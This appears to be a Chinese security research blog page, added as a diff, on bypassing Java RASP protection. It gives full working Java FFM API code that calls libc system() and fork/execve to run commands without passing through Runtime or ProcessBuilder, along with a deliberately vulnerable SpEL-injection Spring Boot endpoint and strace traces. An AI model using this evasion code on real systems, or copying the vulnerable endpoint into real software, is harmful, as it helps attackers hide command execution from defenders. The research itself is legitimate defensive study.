@@ -1,0 +1,739 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>FFM API之RASP绕过 · 月笔记</title>
+<meta name="description" content="引言 Java 命令执行的攻防对抗持续了十余年。从反序列化到 JNDI 注入，再到各类表达式注入，攻防双方围绕 Runtime.exec() 和 ProcessBuilder 这两个入口反复博弈。防守侧的 RASP 产品几乎都将这两个类的关键方法作为核心 Hook 点，配合进程行为审计，构建起了一道看似严密的命令执行防线。 JDK 21…">
+<meta property="og:title" content="FFM API之RASP绕过 · 月笔记">
+<meta property="og:description" content="引言 Java 命令执行的攻防对抗持续了十余年。从反序列化到 JNDI 注入，再到各类表达式注入，攻防双方围绕 Runtime.exec() 和 ProcessBuilder 这两个入口反复博弈。防守侧的 RASP 产品几乎都将这两个类的关键方法作为核心 Hook 点，配合进程行为审计，构建起了一道看似严密的命令执行防线。 JDK 21…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/pylcwfpyxhl35cdc.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/pylcwfpyxhl35cdc.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=运行时安全">运行时安全</a>
+      <span>/</span><span class="crumb-current">运行时安全 / RASP / 攻</span>
+    </nav>
+    <h1>FFM API之RASP绕过</h1>
+    <div class="article-meta">
+      <span>2026-06-08</span><span class="dot">·</span>
+      <span>2.3 万字</span><span class="dot">·</span>
+      <span>约 50 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/pylcwfpyxhl35cdc" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<h1 id="引言">引言<a class="anchor" href="#引言" aria-hidden="true">#</a></h1>
+<p>Java 命令执行的攻防对抗持续了十余年。从反序列化到 JNDI 注入，再到各类表达式注入，攻防双方围绕 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;Runtime.exec()&lt;/font&gt;</code> 和 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;ProcessBuilder&lt;/font&gt;</code> 这两个入口反复博弈。防守侧的 RASP 产品几乎都将这两个类的关键方法作为核心 Hook 点，配合进程行为审计，构建起了一道看似严密的命令执行防线。</p>
+<p>JDK 21 引入了 Foreign Function &amp; Memory API（JEP 442，Third Preview），设计初衷是替代 JNI，为 Java 提供高性能本地互操作能力。但从安全角度看，这套 API 开辟了一条不经过传统 Java API 层的原生代码执行通道——通过 FFM API 直接调用 glibc 的 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;system()&lt;/font&gt;</code> 函数执行命令，整个路径完全不触及 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;Runtime&lt;/font&gt;</code> 或 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;ProcessBuilder&lt;/font&gt;</code>，基于 Java 字节码插桩的 RASP 产品对此无感知。</p>
+<p>更进一步，利用 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;mmap()&lt;/font&gt;</code> 分配带有执行权限的内存区域并加载 Shellcode，可以在 JVM 进程空间内直接执行机器码，不产生任何子进程，对主机入侵检测体系构成结构性挑战。</p>
+<h1 id="ffm-api原理">FFM API原理<a class="anchor" href="#ffm-api原理" aria-hidden="true">#</a></h1>
+<p>FFM API 由 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;java.lang.foreign&lt;/font&gt;</code> 包提供，核心组件如下：</p>
+<div class="table-wrap"><table><thead><tr><th style="text-align:center">核心类/接口</th><th style="text-align:center">职责</th><th style="text-align:center">攻击相关性</th></tr></thead><tbody><tr><td style="text-align:center"><code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;Linker&lt;/font&gt;</code></td><td style="text-align:center">Java 与本地代码的桥梁，提供 downcall（Java→Native）和 upcall（Native→Java）能力</td><td style="text-align:center">核心入口，通过 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;nativeLinker()&lt;/font&gt;</code> 获取</td></tr><tr><td style="text-align:center"><code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;SymbolLookup&lt;/font&gt;</code></td><td style="text-align:center">在已加载的共享库中查找函数符号地址</td><td style="text-align:center">定位 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;system()&lt;/font&gt;</code>、<code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;mmap()&lt;/font&gt;</code>等 libc 函数</td></tr><tr><td style="text-align:center"><code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;FunctionDescriptor&lt;/font&gt;</code></td><td style="text-align:center">描述本地函数的参数和返回值类型</td><td style="text-align:center">必须与目标 C 函数签名严格匹配</td></tr><tr><td style="text-align:center"><code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;MemorySegment&lt;/font&gt;</code></td><td style="text-align:center">表示一段连续的内存区域（堆内或堆外）</td><td style="text-align:center">传递字符串参数、写入 Shellcode</td></tr><tr><td style="text-align:center"><code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;Arena&lt;/font&gt;</code></td><td style="text-align:center">管理 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;MemorySegment&lt;/font&gt;</code> 的生命周期</td><td style="text-align:center">控制分配的内存何时释放</td></tr><tr><td style="text-align:center"><code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;ValueLayout&lt;/font&gt;</code></td><td style="text-align:center">定义基本数据类型的内存布局</td><td style="text-align:center">构造 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;FunctionDescriptor&lt;/font&gt;</code>时使用</td></tr></tbody></table></div>
+<h2 id="调用流程">调用流程<a class="anchor" href="#调用流程" aria-hidden="true">#</a></h2>
+<p>调用一个本地函数分四步：</p>
+<ol><li>获取 Linker — <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;Linker.nativeLinker()&lt;/font&gt;</code> 获取当前平台链接器</li><li>查找符号 — <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;SymbolLookup&lt;/font&gt;</code> 在已加载的库中查找目标函数地址</li><li>创建 MethodHandle — <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;downcallHandle(地址, FunctionDescriptor)&lt;/font&gt;</code> 得到可调用句柄</li><li>分配参数并调用 — <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;Arena&lt;/font&gt;</code> 分配堆外内存存放 C 字符串等参数，<code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;invoke()&lt;/font&gt;</code> 执行</li></ol>
+<h2 id="与jni的差异">与JNI的差异<a class="anchor" href="#与jni的差异" aria-hidden="true">#</a></h2>
+<p>理解这个差异是理解 RASP 绕过的前提：</p>
+<div class="table-wrap"><table><thead><tr><th style="text-align:center">对比维度</th><th style="text-align:center">JNI</th><th style="text-align:center">FFM API</th></tr></thead><tbody><tr><td style="text-align:center">开发方式</td><td style="text-align:center">需编写 C/C++ 代码，编译 .so/.dll</td><td style="text-align:center">纯 Java 代码，无需本地编译</td></tr><tr><td style="text-align:center">部署依赖</td><td style="text-align:center">需要 .so 文件落盘</td><td style="text-align:center">无额外文件，直接调用系统已加载的库</td></tr><tr><td style="text-align:center">安全审计</td><td style="text-align:center">较容易识别（<code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;System.loadLibrary()&lt;/font&gt;</code>调用、文件落盘）</td><td style="text-align:center">纯 Java 调用，不触发文件系统操作</td></tr><tr><td style="text-align:center">RASP 可见性</td><td style="text-align:center">可 Hook <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;System.loadLibrary()&lt;/font&gt;</code></td><td style="text-align:center">不经过任何已知 Hook 点</td></tr></tbody></table></div>
+<p>FFM API 的本质是在 JVM 进程内部，通过 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;MethodHandle&lt;/font&gt;</code> 机制直接发起 Native 函数调用。调用路径为 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;downcallHandle → JVM adapter stub → libffi → 目标 C 函数&lt;/font&gt;</code>，完全绕过 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;java.lang.Runtime&lt;/font&gt;</code> 和 <code>&lt;font style=&quot;background-color:rgba(0, 0, 0, 0.06);&quot;&gt;java.lang.ProcessBuilder&lt;/font&gt;</code> 的代码路径。</p>
+<h1 id="环境部署">环境部署<a class="anchor" href="#环境部署" aria-hidden="true">#</a></h1>
+<h2 id="搭建漏洞环境">搭建漏洞环境<a class="anchor" href="#搭建漏洞环境" aria-hidden="true">#</a></h2>
+<p>JDK版本为21</p>
+<p>构建一个存在 SpEL 表达式注入漏洞的 Spring Boot 应用。这个漏洞模式在实际项目中不罕见——开发者将用户输入直接拼入 SpEL 表达式求值。</p>
+<h3 id="项目结构">项目结构<a class="anchor" href="#项目结构" aria-hidden="true">#</a></h3>
+<p>pom.xml</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">    &lt;dependencies&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;org.springframework.boot&lt;/groupId&gt;
+            &lt;artifactId&gt;spring-boot-starter-web&lt;/artifactId&gt;
+            &lt;version&gt;3.2.5&lt;/version&gt;
+        &lt;/dependency&gt;
+    &lt;/dependencies&gt;
+    &lt;build&gt;
+        &lt;plugins&gt;
+            &lt;plugin&gt;
+                &lt;groupId&gt;org.springframework.boot&lt;/groupId&gt;
+                &lt;artifactId&gt;spring-boot-maven-plugin&lt;/artifactId&gt;
+            &lt;/plugin&gt;
+            &lt;plugin&gt;
+                &lt;groupId&gt;org.apache.maven.plugins&lt;/groupId&gt;
+                &lt;artifactId&gt;maven-compiler-plugin&lt;/artifactId&gt;
+                &lt;version&gt;3.11.0&lt;/version&gt;
+                &lt;configuration&gt;
+                    &lt;source&gt;21&lt;/source&gt;
+                    &lt;target&gt;21&lt;/target&gt;
+                    &lt;release&gt;21&lt;/release&gt;
+                    &lt;compilerArgs&gt;
+                        &lt;arg&gt;--enable-preview&lt;/arg&gt;
+                    &lt;/compilerArgs&gt;
+                &lt;/configuration&gt;
+            &lt;/plugin&gt;
+        &lt;/plugins&gt;
+    &lt;/build&gt;</code></pre></figure>
+<p>VulnApplication.java：</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import org.springframework.boot.SpringApplication;
+import org.springframework.boot.autoconfigure.SpringBootApplication;
+
+@SpringBootApplication
+public class VulnApplication {
+    public static void main(String[] args) {
+        SpringApplication.run(VulnApplication.class, args);
+    }
+}</code></pre></figure>
+<p>VulnController.java（漏洞接口）：</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+import org.springframework.expression.ExpressionParser;
+import org.springframework.expression.spel.standard.SpelExpressionParser;
+import org.springframework.web.bind.annotation.GetMapping;
+import org.springframework.web.bind.annotation.RequestParam;
+import org.springframework.web.bind.annotation.RestController;
+
+@RestController
+public class VulnController {
+
+    private final ExpressionParser parser = new SpelExpressionParser();
+
+    /**
+     * 漏洞接口：直接对用户输入进行 SpEL 求值
+     * 正常用法：GET /calc?expr=1+1  →  返回 &quot;Result: 2&quot;
+     */
+    @GetMapping(&quot;/calc&quot;)
+    public String calc(@RequestParam(&quot;expr&quot;) String expr) {
+        try {
+            Object result = parser.parseExpression(expr).getValue();
+            return &quot;Result: &quot; + result;
+        } catch (Exception e) {
+            return &quot;Error: &quot; + e.getMessage();
+        }
+    }
+}</code></pre></figure>
+<h3 id="编译运行">编译运行<a class="anchor" href="#编译运行" aria-hidden="true">#</a></h3>
+<p>添加一个AppLication</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780542174969-793b5923-ed32-4b54-97e6-033b85598c0e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>编译打包</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780542488381-4dfb345e-1332-42c8-b10b-74df91fb2a63.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>运行jar包，必须添加--enable-preview 以启用 FFM API 预览特性</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780542634945-59f7e365-26e0-41de-9dd2-f70177f91c41.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780542718983-92723674-6e3e-4643-b043-233afd478afb.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>测试，正常</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780542941422-2ce0ced7-ca39-4840-8549-7a7a5bbda737.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h1 id="ffm-api利用方式及原理">FFM API利用方式及原理<a class="anchor" href="#ffm-api利用方式及原理" aria-hidden="true">#</a></h1>
+<p>以完整的代码实现开始介绍FFM API的利用和绕过原理</p>
+<h2 id="ffm-api-直调libc执行系统命令">FFM API 直调libc执行系统命令<a class="anchor" href="#ffm-api-直调libc执行系统命令" aria-hidden="true">#</a></h2>
+<h3 id="代码实现">代码实现<a class="anchor" href="#代码实现" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+import java.lang.foreign.*;
+import java.lang.invoke.MethodHandle;
+
+public class FfmSystemExec {
+
+    public static void main(String[] args) throws Throwable {
+        //通过nativeLinker方法获取连接器Linker，Linker是Java与本地代码之间的桥梁
+        Linker linker = Linker.nativeLinker();
+
+        //通过SymbolLookup找到system函数的内存地址，并存放到MemorySegment中
+        SymbolLookup defaultLookup = linker.defaultLookup();
+        MemorySegment systemAddr = defaultLookup.find(&quot;system&quot;)
+                .orElseThrow(() -&gt; new RuntimeException(&quot;找不到 system() 函数符号&quot;));
+
+        /*
+        * 定义函数描述符和句柄
+        * 在FFM API中，调用MethodHandle和直接调用本地C函数是一样的，不需要写任何封装代码
+        * */
+        MethodHandle systemHandle = linker.downcallHandle(
+                systemAddr,
+                FunctionDescriptor.of(
+                        //返回值类型：int
+                        ValueLayout.JAVA_INT,
+                        //参数类型：字符串指针
+                        ValueLayout.ADDRESS  
+                )
+        );
+
+        /*
+        * 创建一个Arena内存池，将Java的String转换成C语言的const char*，并分配在堆外内存中
+        * 调用system方法
+        * */
+        try (Arena arena = Arena.ofConfined()) {
+            MemorySegment cmdStr = arena.allocateUtf8String(&quot;id &amp;&amp; whoami&quot;);
+
+            System.out.println(&quot;[*] 通过 FFM API 调用 libc system()...&quot;);
+            int exitCode = (int) systemHandle.invoke(cmdStr);
+            System.out.println(&quot;[*] system() 返回值: &quot; + exitCode);
+        }
+    }
+}</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">java --enable-preview --source 21 .\FfmSystemExec.java</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780544328351-6be6d284-d97d-4116-9619-8cf499abb843.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"> </p>
+<p>通过JVM adapter stub直接跳转到libc system 的机器码入口，整个过程中没有任何代码涉及 <code>java.lang.Runtime</code>、<code>java.lang.ProcessBuilder</code> 或 <code>java.lang.ProcessImpl</code>。 从 JVM 角度看，这只是一次 <code>MethodHandle.invoke()</code> 调用。从操作系统角度看，<code>system()</code> 内部的 <code>fork()+execve()</code> 由 libc 发起，完全在 Java 字节码插桩的感知范围之外。</p>
+<p>:::info<br>
+<strong>adapter stub</strong> 是 HotSpot 生成的一小段机器码，用来在解释器、JIT 编译代码、native/runtime 之间转换调用约定，使它们可以互相调用。</p>
+<p>:::</p>
+<h2 id="fork-execve-精细控制">fork + execve 精细控制<a class="anchor" href="#fork-execve-精细控制" aria-hidden="true">#</a></h2>
+<p><code>system()</code> 内部通过 <code>/bin/sh -c</code> 执行命令，进程树中会出现 <code>sh</code> 进程，可能被 EDR 捕获。直接调用 <code>fork()+execve()</code> 可以避免中间 shell 进程</p>
+<p>**fork() + execve() **是 Unix/Linux 里创建新程序进程的经典方式：先复制当前进程，再把子进程替换成另一个程序。</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text"> pid_t pid = fork();                                                                                                          
+                                                                                                                               
+  if (pid == 0) {                                                                                                              
+      // 子进程                                                                                                                
+      execve(&quot;/bin/ls&quot;, argv, envp);                                                                                           
+  } else {                                                                                                                     
+      // 父进程                                                                                                                
+      waitpid(pid, NULL, 0);                                                                                                   
+  } </code></pre></figure>
+<p>Java实现：</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+import java.lang.foreign.*;
+import java.lang.invoke.MethodHandle;
+
+public class FfmForkExecve {
+    public static void stealthExec(String program, String... argv) throws Throwable {
+        Linker linker = Linker.nativeLinker();
+        SymbolLookup lookup = linker.defaultLookup();
+
+        MethodHandle fork = linker.downcallHandle(
+                lookup.find(&quot;fork&quot;).orElseThrow(),
+                FunctionDescriptor.of(ValueLayout.JAVA_INT)
+        );
+
+        MethodHandle execve = linker.downcallHandle(
+                lookup.find(&quot;execve&quot;).orElseThrow(),
+                FunctionDescriptor.of(
+                        ValueLayout.JAVA_INT,
+                        ValueLayout.ADDRESS,
+                        ValueLayout.ADDRESS,
+                        ValueLayout.ADDRESS
+                )
+        );
+
+        MethodHandle waitpid = linker.downcallHandle(
+                lookup.find(&quot;waitpid&quot;).orElseThrow(),
+                FunctionDescriptor.of(
+                        ValueLayout.JAVA_INT,
+                        ValueLayout.JAVA_INT,
+                        ValueLayout.ADDRESS,
+                        ValueLayout.JAVA_INT
+                )
+        );
+
+        try (Arena arena = Arena.ofConfined()) {
+            //Fork前准备好所有数据
+            MemorySegment pathSeg = arena.allocateUtf8String(program);
+            // argv 数组: [program, arg1, ..., NULL]
+            // 每个指针 8 字节 (x86_64)，手动计算总大小
+            // 构造argv数组，分配一段native内存，存放多个地址
+            int ptrCount = argv.length + 2;
+            long ptrSize = ValueLayout.ADDRESS.byteSize();
+            MemorySegment argvArray = arena.allocate(ptrSize * ptrCount, ptrSize);
+            argvArray.setAtIndex(ValueLayout.ADDRESS, 0, pathSeg);
+            //每个Java字符串都会被转换成C字符串，然后将地址写进argvArray
+            for (int i = 0; i &lt; argv.length; i++) {
+                argvArray.setAtIndex(ValueLayout.ADDRESS, i + 1, arena.allocateUtf8String(argv[i]));
+            }
+            // 设置argvArray数组最后一位为NULL，否则execve不知道在哪结束
+            argvArray.setAtIndex(ValueLayout.ADDRESS, argv.length + 1, MemorySegment.NULL);
+
+            //刷新缓冲区
+            System.out.flush();
+            //执行Fork，获取父进程pid
+            int pid = (int) fork.invoke();
+            if (pid == 0) {
+
+                execve.invoke(pathSeg, argvArray, MemorySegment.NULL);
+                //使用特殊的halt，防止死锁
+                Runtime.getRuntime().halt(1);
+
+            } else if (pid &gt; 0) {
+                //分配了一个native int，用来接收 waitpid() 写入的子进程状态
+                MemorySegment status = arena.allocate(
+                        ValueLayout.JAVA_INT.byteSize(),
+                        ValueLayout.JAVA_INT.byteAlignment());
+                //等价于waitpid(pid, &amp;status, 0),父进程等待子进程结束
+                System.out.println(&quot;[*] 父进程正在等待子进程 (PID: &quot; + pid + &quot;) ...&quot;);
+                waitpid.invoke(pid, status, 0);
+                System.out.println(&quot;[*] 子进程退出，状态码: &quot;
+                        + status.get(ValueLayout.JAVA_INT, 0));
+            } else  {
+                System.out.println(&quot;Fork 失败&quot;);
+            }
+        }
+    }
+
+    public static void main(String[] args) throws Throwable {
+        System.out.println(&quot;[*] 通过 fork+execve 执行 id ...&quot;);
+        stealthExec(&quot;/usr/bin/id&quot;);
+    }
+}</code></pre></figure>
+<p>要注意Java 虚拟机是一个高度多线程的环境（即使你只写了一个 main，后台也有 GC 线程、JIT 编译线程、信号处理线程等）。</p>
+<ul><li><strong>Linux 的 <em></strong>*fork()<strong>*</em> 特性</strong>：当一个多线程程序调用 fork() 时，子进程只会继承<strong>调用 fork 的那个线程</strong>，其他所有线程（GC、JIT 等）在子进程中都会瞬间消失。</li><li><strong>锁的噩梦</strong>：如果在 fork() 发生的那一刻，父进程的某个后台线程（比如正在进行垃圾回收的线程）正好持有一个内部锁（例如内存分配锁或 System.out 的 IO 锁），那么在子进程中，<strong>这个锁将永远处于“被占用”状态</strong>，因为那个持有锁的线程在子进程里根本不存在。</li><li><strong>结果</strong>：你的子进程在调用 arena.allocateUtf8String 或 System.out.println 时，会因为尝试获取一个永远无法释放的锁而<strong>永久死锁</strong>。</li></ul>
+<p>当子进程死锁后，它既不会执行 execve，也不会退出。而父进程还在等待子进程结束。<strong>父子进程互相等待，程序彻底卡死。</strong></p>
+<p>所以我们需要再fork之前完成所有的内存分配，而子进程只直接调用execve，并且子进程中不能使用System.out<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780561747911-7f5d811c-6358-46d7-a29d-9576609334ee.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="strace验证执行链差异">strace验证执行链差异<a class="anchor" href="#strace验证执行链差异" aria-hidden="true">#</a></h2>
+<p>代码层面分析了调用链差异，但最有说服力的是从内核系统调用层面直接观测。通过 <code>strace</code> 跟踪两种命令执行方式的系统调用序列，可以直观看到路径差异。</p>
+<h3 id="传统runtimeexec的strace输出">传统Runtime.exec的strace输出<a class="anchor" href="#传统runtimeexec的strace输出" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public class TraditionalExec {
+     public static void main(String[] args) throws Exception {
+         System.out.println(&quot;[*] 调用 Runtime.exec()...&quot;);
+         Process p = Runtime.getRuntime().exec(new String[]{&quot;/usr/bin/id&quot;});
+         p.getInputStream().transferTo(System.out);
+         p.waitFor();
+     }
+ }</code></pre></figure>
+<p>编译并用 strace 跟踪（<code>-f</code> 跟踪子进程，<code>-e trace=process</code> 只显示进程相关的系统调用）：</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">javac TraditionalExec.java
+strace -f -e trace=clone,clone3,execve -o trace_traditional.txt \
+    java TraditionalExec</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780562087540-4f270c91-baff-43a3-a6a2-0a4f9fd57704.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer">这就是 <code>ProcessImpl.forkAndExec()</code> 的底层实现 — 它用 <code>clone3(CLONE_VFORK)</code> 创建子进程，然后子进程立刻调用 <code>execve</code> 替换为目标程序。</p>
+<blockquote><p> <code>clone3(CLONE_VFORK)</code> 是由 <code>ProcessImpl.forkAndExec() (Windows中是create方法)</code> 这个 JNI 方法发起的，而 <code>forkAndExec()</code> 的 Java 层调用入口是 <code>ProcessBuilder.start()</code> → <code>ProcessImpl.&lt;init&gt;</code>。RASP 在 Java 字节码层面对这些类做了插桩，所以在 <code>clone3</code> 发生之前就已经拦截了。</p></blockquote>
+<h3 id="ffm-api方式的strace输出">FFM API方式的strace输出<a class="anchor" href="#ffm-api方式的strace输出" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">javac --enable-preview --source 21 FfmSystemExec.java
+strace -f -e trace=clone,clone3,execve -o trace_ffm.txt \
+    java --enable-preview FfmSystemExec</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780563039172-d443b400-fe21-46de-8a03-47ebf5acdcac.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
